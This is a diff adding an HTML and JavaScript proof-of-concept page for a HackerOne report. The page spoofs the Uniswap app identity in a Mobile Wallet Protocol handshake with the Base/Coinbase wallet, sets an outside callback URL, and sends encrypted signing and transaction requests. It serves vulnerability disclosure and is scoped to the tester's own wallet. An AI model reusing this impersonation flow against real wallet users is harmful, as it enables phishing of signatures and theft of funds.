@@ -1,0 +1,333 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>MWP live verification — HackerOne #4236955 (test page)</title>
+<style>
+  body { font-family: sans-serif; max-width: 760px; margin: 0 auto; padding: 16px; line-height: 1.5; }
+  h1 { font-size: 20px; } h2 { font-size: 16px; margin-top: 28px; }
+  textarea { width: 100%; box-sizing: border-box; font-family: monospace; font-size: 12px; }
+  button { display: block; width: 100%; padding: 12px; margin: 8px 0; font-size: 16px; }
+  button:disabled { opacity: .45; }
+  .warn { background: #fff3cd; border: 1px solid #d9a400; padding: 10px; }
+  .ok { background: #e6f4ea; border: 1px solid #2e7d32; padding: 10px; }
+  #log { white-space: pre-wrap; background: #f2f2f2; padding: 10px; font-size: 13px; min-height: 120px; }
+  code { word-break: break-all; }
+  .small { font-size: 13px; color: #444; }
+</style>
+</head>
+<body>
+<h1>MWP live verification — HackerOne #4236955</h1>
+<p><b>Test page only.</b> This page starts a Mobile Wallet Protocol handshake
+that claims the example dApp <code>com.uniswap.app</code> with callback
+<code>https://untunge.github.io/</code>, exactly as requested by the HackerOne triager
+for report #4236955. It uses <b>your own wallet and test funds only</b>.
+No real funds are moved by the handshake or by <code>personal_sign</code>.
+The optional <code>eth_sendTransaction</code> sends <b>0 ETH to your own
+address</b> (only network gas is paid, on mainnet).</p>
+
+<div class="warn"><b>Before you tap anything:</b> read
+RECORDING-CHECKLIST.md in the evidence pack. Start the screen recording
+<b>before</b> tapping “Open in Base app”, and do not stop it until the
+follow-up request screen is shown. The wallet must be the <b>current Base
+app from Google Play</b>, logged into <b>your own wallet</b>.</div>
+
+<h2>1. Session</h2>
+<p class="small">A fresh ECDH P-256 keypair is generated in this browser for
+this demo session only (the same key type the Android SDK uses). The private
+key never leaves this browser; it is kept in localStorage so the page can
+finish the session when the wallet returns to the callback URL. Tap
+“Clear session” when the demo is done.</p>
+<p>Own public key (sender): <code id="ownPub">…</code></p>
+<p>Wallet account: <code id="account">not connected yet</code></p>
+<p><button id="btnClear">Clear session keys</button></p>
+
+<h2>2. Handshake (step 1)</h2>
+<p>Message JSON (unencrypted, exactly as sent):</p>
+<textarea id="hsJson" rows="12" readonly></textarea>
+<p>Exact handshake URL (this is what the triager asked to see):</p>
+<textarea id="hsUrl" rows="5" readonly></textarea>
+<p><button id="btnCopy">Copy handshake URL</button></p>
+<p><button id="btnOpen">Open in Base app (go.cb-w.com)</button></p>
+<p><button id="btnOpenFb">Fallback: open via wallet.coinbase.com</button></p>
+<p class="small">Both buttons send the <b>same</b> message; only the link
+host differs. If Android shows an app chooser, pick the <b>Base</b> app and
+note which app opened in the recording.</p>
+
+<h2>3. Follow-up request (step 2 — after the wallet returns here)</h2>
+<p class="small">These buttons stay disabled until the handshake response
+arrives back at this page (the wallet opens the callback URL with
+<code>?p=…</code>). Do <code>personal_sign</code> first — it moves no funds
+and costs no gas. The transaction button is optional; the triager asked
+for “eth_sendTransaction <b>or</b> personal_sign”.</p>
+<p><button id="btnSign" disabled>personal_sign — sign test message (no funds)</button></p>
+<p><button id="btnTx" disabled>eth_sendTransaction — 0 ETH to my own address (gas only)</button></p>
+<p>Last follow-up result:</p>
+<textarea id="followResult" rows="4" readonly></textarea>
+
+<h2>4. Log</h2>
+<pre id="log"></pre>
+
+<script>
+"use strict";
+/* MWP live-verification starter — HackerOne #4236955 (R2-MWP-01).
+ *
+ * Wire format verified against the public SDK in
+ * repos/coinbase_wallet-mobile-sdk (docs/docs/spec/*.md and the Android
+ * client SDK source):
+ * - Handshake URL: https://go.cb-w.com/wsegue?p=<base64(JSON)> (URL-encoded);
+ *   fallback host https://wallet.coinbase.com/wsegue (spec/messages.md).
+ * - Handshake message (NOT encrypted): {version, sender, content:{handshake:
+ *   {appId, callback, initialActions}}, timestamp, callbackUrl, uuid}.
+ * - sender = base64 of the X.509/SPKI encoding of the ECDH P-256 public key
+ *   (Android: PublicKey.getEncoded(); here: crypto.subtle.exportKey("spki")).
+ * - timestamp = epoch milliseconds (Android Date.getTime()).
+ * - Follow-up requests ARE encrypted: the Request object is JSON-encoded,
+ *   AES-GCM encrypted with the raw ECDH shared secret (32 bytes, no KDF),
+ *   AAD = ASCII "encrypted data", Tink format = 12-byte random nonce ||
+ *   ciphertext || 16-byte tag, base64-encoded into content.request.data
+ *   (Android: Cipher.kt / MessageConverter.kt).
+ * - personal_sign paramsJson = {"address","message"}; eth_sendTransaction
+ *   paramsJson = SendTransaction fields (Web3JsonRPC.kt).
+ */
+const CONFIG = {
+  appId: "com.uniswap.app",            // victim example from the PoC — NOT our app
+  callback: "https://untunge.github.io/",      // free GitHub Pages subdomain (Untunge); see README.md
+  hostPrimary: "https://go.cb-w.com/wsegue",
+  hostFallback: "https://wallet.coinbase.com/wsegue",
+  version: "1.0.3",
+  storeKey: "mwp4236955-session-v1",
+  signMessage: "HackerOne #4236955 live verification test by 0xbanu — test signature only, no funds"
+};
+const AAD = new TextEncoder().encode("encrypted data");
+let ownKeyPair = null;      // {publicKey, privateKey} CryptoKeys
+let ownPubB64 = "";         // base64(SPKI DER)
+let peerPubB64 = "";        // wallet sender from handshake response
+let secretBytes = null;     // raw ECDH shared secret, Uint8Array(32)
+let account = null;         // {chain, networkId, address}
+
+function log(msg) {
+  const el = document.getElementById("log");
+  el.textContent += "[" + new Date().toISOString() + "] " + msg + "\n";
+}
+function b64encode(bytes) {
+  let s = "";
+  bytes.forEach(b => { s += String.fromCharCode(b); });
+  return btoa(s);
+}
+function b64decode(str) {
+  const bin = atob(str.replace(/\s/g, ""));
+  const out = new Uint8Array(bin.length);
+  for (let i = 0; i < bin.length; i++) out[i] = bin.charCodeAt(i);
+  return out;
+}
+function utf8(str) { return new TextEncoder().encode(str); }
+function uuid() { return crypto.randomUUID(); }
+
+async function ensureKeys() {
+  try {
+    const saved = JSON.parse(localStorage.getItem(CONFIG.storeKey) || "null");
+    if (saved && saved.privJwk && saved.pubB64) {
+      ownKeyPair = {
+        privateKey: await crypto.subtle.importKey("jwk", saved.privJwk,
+          { name: "ECDH", namedCurve: "P-256" }, true, ["deriveBits"]),
+        publicKey: await crypto.subtle.importKey("spki", b64decode(saved.pubB64),
+          { name: "ECDH", namedCurve: "P-256" }, true, [])
+      };
+      ownPubB64 = saved.pubB64;
+      peerPubB64 = saved.peerB64 || "";
+      if (saved.secretB64) secretBytes = b64decode(saved.secretB64);
+      if (saved.account) { account = saved.account; showAccount(); }
+      log("Restored demo session keys from this browser.");
+      return;
+    }
+  } catch (e) { log("Could not restore stored keys (" + e.message + "); generating new ones."); }
+  ownKeyPair = await crypto.subtle.generateKey(
+    { name: "ECDH", namedCurve: "P-256" }, true, ["deriveBits"]);
+  const spki = new Uint8Array(await crypto.subtle.exportKey("spki", ownKeyPair.publicKey));
+  const privJwk = await crypto.subtle.exportKey("jwk", ownKeyPair.privateKey);
+  ownPubB64 = b64encode(spki);
+  try {
+    localStorage.setItem(CONFIG.storeKey, JSON.stringify({ privJwk, pubB64: ownPubB64 }));
+  } catch (e) { log("WARNING: could not save session keys (" + e.message + ")."); }
+  log("Generated fresh demo ECDH P-256 keypair for this session.");
+}
+function saveSession() {
+  try {
+    const saved = JSON.parse(localStorage.getItem(CONFIG.storeKey) || "{}");
+    saved.peerB64 = peerPubB64;
+    if (secretBytes) saved.secretB64 = b64encode(secretBytes);
+    if (account) saved.account = account;
+    localStorage.setItem(CONFIG.storeKey, JSON.stringify(saved));
+  } catch (e) { log("WARNING: could not save session (" + e.message + ")."); }
+}
+function showAccount() {
+  document.getElementById("account").textContent =
+    account ? (account.address + " (chain " + account.chain + ", networkId " + account.networkId + ")") : "not connected yet";
+  document.getElementById("btnSign").disabled = !account;
+  document.getElementById("btnTx").disabled = !account;
+}
+function buildHandshakeMessage() {
+  return {
+    version: CONFIG.version,
+    sender: ownPubB64,
+    content: { handshake: {
+      appId: CONFIG.appId,
+      callback: CONFIG.callback,
+      initialActions: [{ method: "eth_requestAccounts", paramsJson: "{}", optional: false }]
+    }},
+    timestamp: Date.now(),
+    callbackUrl: CONFIG.callback,
+    uuid: uuid()
+  };
+}
+function messageToUrl(host, messageObj) {
+  const json = JSON.stringify(messageObj);
+  const p = b64encode(utf8(json));
+  return host + "?p=" + encodeURIComponent(p);
+}
+function refreshHandshake() {
+  const msg = buildHandshakeMessage();
+  document.getElementById("hsJson").textContent = JSON.stringify(msg, null, 2);
+  document.getElementById("hsUrl").textContent = messageToUrl(CONFIG.hostPrimary, msg);
+  return msg;
+}
+async function deriveSecret(peerSpkiB64) {
+  const peerKey = await crypto.subtle.importKey("spki", b64decode(peerSpkiB64),
+    { name: "ECDH", namedCurve: "P-256" }, false, []);
+  const bits = await crypto.subtle.deriveBits(
+    { name: "ECDH", public: peerKey }, ownKeyPair.privateKey, 256);
+  return new Uint8Array(bits);
+}
+async function aesKey() {
+  return crypto.subtle.importKey("raw", secretBytes, { name: "AES-GCM" }, false, ["encrypt", "decrypt"]);
+}
+async function encryptRequest(requestObj) {
+  const key = await aesKey();
+  const iv = crypto.getRandomValues(new Uint8Array(12));
+  const ct = new Uint8Array(await crypto.subtle.encrypt(
+    { name: "AES-GCM", iv, additionalData: AAD, tagLength: 128 },
+    key, utf8(JSON.stringify(requestObj))));
+  const out = new Uint8Array(12 + ct.byteLength);
+  out.set(iv, 0); out.set(ct, 12);
+  return b64encode(out);
+}
+async function decryptResponseData(dataB64) {
+  const raw = b64decode(dataB64);
+  const iv = raw.slice(0, 12), ct = raw.slice(12);
+  const key = await aesKey();
+  const pt = await crypto.subtle.decrypt(
+    { name: "AES-GCM", iv, additionalData: AAD, tagLength: 128 }, key, ct);
+  return new TextDecoder().decode(pt);
+}
+function parseIncomingP() {
+  const q = new URLSearchParams(location.search).get("p");
+  return q ? JSON.parse(new TextDecoder().decode(b64decode(q))) : null;
+}
+async function handleReturn() {
+  let msg;
+  try { msg = parseIncomingP(); } catch (e) {
+    log("Could not parse the wallet return (?p=): " + e.message);
+    return;
+  }
+  if (!msg) return;
+  log("Wallet returned to the callback URL. Message sender: " + (msg.sender || "?"));
+  document.getElementById("followResult").textContent = JSON.stringify(msg, null, 2);
+  if (msg.content && msg.content.failure) {
+    log("Wallet reported failure: " + JSON.stringify(msg.content.failure));
+    return;
+  }
+  if (!msg.sender) { log("Return has no sender public key; cannot derive a session."); return; }
+  peerPubB64 = msg.sender;
+  try { secretBytes = await deriveSecret(peerPubB64); }
+  catch (e) { log("Could not derive the shared secret: " + e.message); return; }
+  log("Derived the ECDH shared secret with the wallet.");
+  if (msg.content && msg.content.response && !msg.content.response.data) {
+    // Plaintext handshake response: values[0].result.value is a JSON string.
+    try {
+      const v = msg.content.response.values[0].result.value;
+      account = JSON.parse(v);
+      showAccount(); saveSession();
+      log("Handshake response: connected account " + account.address + ".");
+      document.getElementById("followResult").textContent =
+        "HANDSHAKE OK — account: " + account.address + "\n" + JSON.stringify(msg, null, 2);
+    } catch (e) { log("Could not read the handshake account: " + e.message); }
+  } else if (msg.content && msg.content.response && msg.content.response.data) {
+    try {
+      const plain = await decryptResponseData(msg.content.response.data);
+      log("Decrypted follow-up response: " + plain);
+      document.getElementById("followResult").textContent = plain;
+      saveSession();
+    } catch (e) { log("Could not decrypt the follow-up response: " + e.message); }
+  } else {
+    log("Return has an unexpected shape; full message shown above.");
+  }
+  saveSession();
+}
+async function sendEncryptedRequest(actions) {
+  if (!account || !secretBytes) { log("No session yet — do the handshake first."); return; }
+  const requestObj = { actions, account: { chain: account.chain, networkId: account.networkId, address: account.address } };
+  const data = await encryptRequest(requestObj);
+  const msg = {
+    version: CONFIG.version,
+    sender: ownPubB64,
+    content: { request: { data } },
+    timestamp: Date.now(),
+    callbackUrl: CONFIG.callback,
+    uuid: uuid()
+  };
+  const url = messageToUrl(CONFIG.hostPrimary, msg);
+  log("Opening follow-up request: " + actions.map(a => a.method).join(", "));
+  location.href = url;
+}
+async function doPersonalSign() {
+  if (!account) return;
+  await sendEncryptedRequest([{ method: "personal_sign",
+    paramsJson: JSON.stringify({ address: account.address, message: CONFIG.signMessage }),
+    optional: false }]);
+}
+async function doSendTx() {
+  if (!account) return;
+  const ok = confirm("This sends a 0-ETH transaction to your OWN address on mainnet (chainId 1). Only network gas is paid. Continue?");
+  if (!ok) { log("eth_sendTransaction cancelled by the user."); return; }
+  await sendEncryptedRequest([{ method: "eth_sendTransaction",
+    paramsJson: JSON.stringify({ fromAddress: account.address, toAddress: account.address,
+      weiValue: "0", data: "0x", nonce: null, gasPriceInWei: null, maxFeePerGas: null,
+      maxPriorityFeePerGas: null, gasLimit: null, chainId: "1", actionSource: null }),
+    optional: false }]);
+}
+document.getElementById("btnCopy").addEventListener("click", async () => {
+  try { await navigator.clipboard.writeText(document.getElementById("hsUrl").value); log("Handshake URL copied."); }
+  catch (e) { log("Copy failed — select the URL text manually. (" + e.message + ")"); }
+});
+document.getElementById("btnOpen").addEventListener("click", () => {
+  const msg = refreshHandshake();
+  log("Opening handshake URL (go.cb-w.com): " + messageToUrl(CONFIG.hostPrimary, msg));
+  location.href = messageToUrl(CONFIG.hostPrimary, msg);
+});
+document.getElementById("btnOpenFb").addEventListener("click", () => {
+  const msg = refreshHandshake();
+  log("Opening handshake URL (wallet.coinbase.com fallback).");
+  location.href = messageToUrl(CONFIG.hostFallback, msg);
+});
+document.getElementById("btnSign").addEventListener("click", () => { doPersonalSign().catch(e => log("personal_sign error: " + e.message)); });
+document.getElementById("btnTx").addEventListener("click", () => { doSendTx().catch(e => log("eth_sendTransaction error: " + e.message)); });
+document.getElementById("btnClear").addEventListener("click", () => {
+  try { localStorage.removeItem(CONFIG.storeKey); } catch (e) {}
+  location.href = location.pathname;
+});
+(async function init() {
+  if (!crypto.subtle) {
+    log("ERROR: WebCrypto is not available — this page must be served over HTTPS (or http://localhost).");
+    return;
+  }
+  await ensureKeys();
+  document.getElementById("ownPub").textContent = ownPubB64;
+  refreshHandshake();
+  showAccount();
+  await handleReturn();
+})();
+</script>
+</body>
+</html>
